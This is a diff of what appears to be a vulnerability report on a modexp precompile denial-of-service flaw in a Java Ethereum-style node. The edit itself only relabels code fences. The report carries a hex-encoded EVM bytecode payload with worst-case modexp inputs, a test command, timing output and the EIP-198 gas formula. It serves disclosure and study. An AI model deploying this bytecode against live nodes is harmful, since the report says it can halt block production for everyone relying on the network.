@@ -40,7 +40,7 @@ sufficient to halt all block production on affected node.
 
 ### Crafted EVM Bytecode Payload
 
-```
+```text
 # Hex-encoded EVM bytecode invoking modexp (0x05) via STATICCALL with worst-case inputs
 3332335b59313660d53d601c30303030333333333d601c30303030333333333333321b1b1b1b325b593136
 605858425a606052015952601d52609880808060006000600536f1603d3333321b1b1b1b32365b315960
@@ -67,7 +67,7 @@ java -Xmx10G -cp rskj-core.jar org.ethereum.vm.ModexpDosTest
 
 ### Execution Timing (confirmed run)
 
-```
+```text
 # Massive gap between real and user time = JVM in GC, not arithmetic
 real    8m23.429s
 user    0m3.147s
@@ -76,7 +76,7 @@ sys     0m0.265s
 
 ### EIP-198 Gas Cost Formula
 
-```
+```text
 gas_cost = max(200, floor(adjusted_exponent_length * max(Bsize, Msize)^2 / GQUADDIVISOR))
 
 GQUADDIVISOR = 20 (constant per EIP-198)
